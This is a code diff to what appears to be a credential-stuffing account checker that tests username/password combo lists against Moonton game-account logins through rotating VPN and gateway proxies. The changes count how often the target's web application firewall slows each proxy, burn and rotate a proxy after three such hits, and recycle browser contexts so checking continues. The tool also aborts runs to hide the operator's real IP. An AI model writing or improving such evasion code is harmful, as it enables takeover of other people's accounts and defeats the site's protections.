@@ -4449,6 +4449,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             res_json['decrypted_data'] = res_json['data']
 
         kind = classify(res_json)
+        if isinstance(res_json, dict) and drag_count > 0:
+            res_json['_waf_drag'] = drag_count
         return kind, res_json
 
     except Exception as e:
@@ -4465,6 +4467,7 @@ _STATIC_CACHE = {}  # url -> (status, headers, body_bytes)
 _CACHE_LOCKS: dict[str, asyncio.Lock] = {}
 _CACHE_DIRTY = 0
 _PROXY_FAILS: dict[tuple[str, str], int] = {}
+_PROXY_WAF_STREAK: dict[tuple[str, str], int] = {}
 _PROXY_LOAD: dict[str, int] = {}
 
 def _calc_multi_vpn_slots(workers: int) -> int:
@@ -4614,6 +4617,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                 if code == 200 and isinstance(res, dict) and res.get('ok'):
                     ok_rot = True
                     _PROXY_FAILS[pk] = 0
+                    _PROXY_WAF_STREAK.pop(pk, None)
                     new_raw = res.get('proxy')
                     if isinstance(new_raw, str) and new_raw:
                         new_p = parse_proxy(new_raw)
@@ -4623,6 +4627,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                             if new_pk != pk:
                                 _VPNPOOL_CFG['proxy_urls'].pop(pk, None)
                                 _PROXY_FAILS[new_pk] = 0
+                                _PROXY_WAF_STREAK.pop(new_pk, None)
                             _VPNPOOL_CFG['proxy_urls'][new_pk] = new_raw
                             if isinstance(proxy, dict):
                                 proxy['server'] = new_p['server']
@@ -4676,6 +4681,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                 if p.returncode == 0 and in_file:
                     ok_rot = True
                     _PROXY_FAILS[pk] = 0
+                    _PROXY_WAF_STREAK.pop(pk, None)
                     _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}VPN Pool slot #{slot} rotated ✓{W}")
                 else:
                     _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}VPN Pool slot #{slot} failed to rotate{W}")
@@ -5589,10 +5595,20 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         _acct_retries.pop(_norm_combo_key(u, pw), None)
                         if my_gen == ctx_gen:
                             ctx_accts += 1
+                        waf_proxy_burned = False
                         if cur_proxy_info:
-                            pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', ''))
-                            if _PROXY_FAILS.get(pk, 0) > 0:
-                                _PROXY_FAILS[pk] = _PROXY_FAILS[pk] - 1
+                            pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '')
+                            if int(res_data.get('_waf_drag') or 0) > 0:
+                                _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
+                                if _PROXY_WAF_STREAK[pk] >= 3 and (len(pool) > 1 or _VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')):
+                                    _PROXY_WAF_STREAK[pk] = 0
+                                    _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
+                                    _maybe_rotate_vpnpool_slot(cur_proxy_info)
+                                    waf_proxy_burned = True
+                            else:
+                                _PROXY_WAF_STREAK.pop(pk, None)
+                                if _PROXY_FAILS.get(pk, 0) > 0:
+                                    _PROXY_FAILS[pk] = _PROXY_FAILS[pk] - 1
                         _PERF.mark_check()
                         _PERF.on_outcome('OK', time.monotonic() - t_try)
                         if kind == 'VALID' and valid_lookup_q is not None:
@@ -5619,8 +5635,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                 pre_vpn_gen = ctx_gen
                                 if await vpn_coord.coordinate('proactive', seen_vpn_ep, browser_state, stats):
                                     await _recover_ctx(pre_vpn_gen, 'rotate')
-                            elif ctx_accts >= ACCOUNTS_PER_CTX or (browser_state is not None and (browser_state['recycling'] or browser_state.get('force_recycle'))):
-                                await _recover_ctx(my_gen, 'periodic_rotate')
+                            elif waf_proxy_burned or ctx_accts >= ACCOUNTS_PER_CTX or (browser_state is not None and (browser_state['recycling'] or browser_state.get('force_recycle'))):
+                                await _recover_ctx(my_gen, 'rotate' if waf_proxy_burned else 'periodic_rotate')
                         break
 
                     # Do NOT burn account retries if another tab rotated/refreshed context OR VPN rotation is active/completed mid-flight
@@ -6536,6 +6552,7 @@ async def async_main():
             _VPNPOOL_CFG.clear()
             _VPNPOOL_CFG.update(_saved_vpncfg)
             _PROXY_FAILS.clear()
+            _PROXY_WAF_STREAK.clear()
             _gw_srv.shutdown()
             _gw_srv.server_close()
         print("[✓] All self-tests passed successfully!")
@@ -7231,15 +7248,25 @@ async def async_main():
                 p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
                 return
             if vpn_api_url and not getattr(args, 'retest_proxies', False):
-                # Quick latency sort (4.5s cap) ranks fastest first; only retry slower 8s probe if zero passed <4.5s
+                # Quick latency sort (4.5s cap) ranks fastest first; rotate slow/405 slots in background instead of shrinking pool
                 p_out(f"{c(CYAN)}[*] Ranking {len(raw_p)} gateway proxies by Moonton RTT...{W}")
                 ranked = await test_proxies(raw_p, concurrency=20, timeout_s=4.5, max_ping_ms=4500)
-                if not ranked:
+                if ranked:
+                    seen_rp = {rp for rp, _ in ranked}
+                    extra_proxies = []
+                    for rp in raw_p:
+                        if rp not in seen_rp:
+                            parsed_p = parse_proxy(rp)
+                            if parsed_p:
+                                extra_proxies.append((rp, parsed_p))
+                                _maybe_rotate_vpnpool_slot(parsed_p)
+                    good_proxies = list(ranked) + extra_proxies
+                else:
                     ranked = await test_proxies(raw_p, concurrency=16, timeout_s=8, max_ping_ms=8000, allow_waf_fallback=True)
-                good_proxies = list(ranked)
+                    good_proxies = list(ranked)
                 fast_cap = good_proxies[:max(45, NUM_CONTEXTS * 3)] if good_proxies else []
                 if fast_cap:
-                    p_out(f"{c(GREEN)}[*] Using {len(fast_cap)} gateway proxies ({len(ranked)} live) ✓{W}")
+                    p_out(f"{c(GREEN)}[*] Using {len(fast_cap)} gateway proxies ({len(ranked)} <4.5s) ✓{W}")
             else:
                 p_out(f"{c(CYAN)}[*] Testing proxy ping against Moonton API ({len(raw_p)} proxies)...{W}")
                 good_proxies = await test_proxies(raw_p, concurrency=16, timeout_s=(8 if vpn_api_url else 0), max_ping_ms=(8000 if vpn_api_url else 0))
@@ -7262,6 +7289,7 @@ async def async_main():
                 return
 
         _PROXY_FAILS.clear()
+        _PROXY_WAF_STREAK.clear()
         stats['total'] = len(queue)
         stats['start'] = time.time()
         _PERF.reset()
@@ -7425,6 +7453,7 @@ async def async_main():
             wave_idx = 0
             while combo_q.pending > 0 and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                 _PROXY_FAILS.clear()
+                _PROXY_WAF_STREAK.clear()
                 _PROXY_LOAD.clear()
                 checked_before = stats['checked']
                 wave_limit = checked_before + WAVE_REFRESH_EVERY
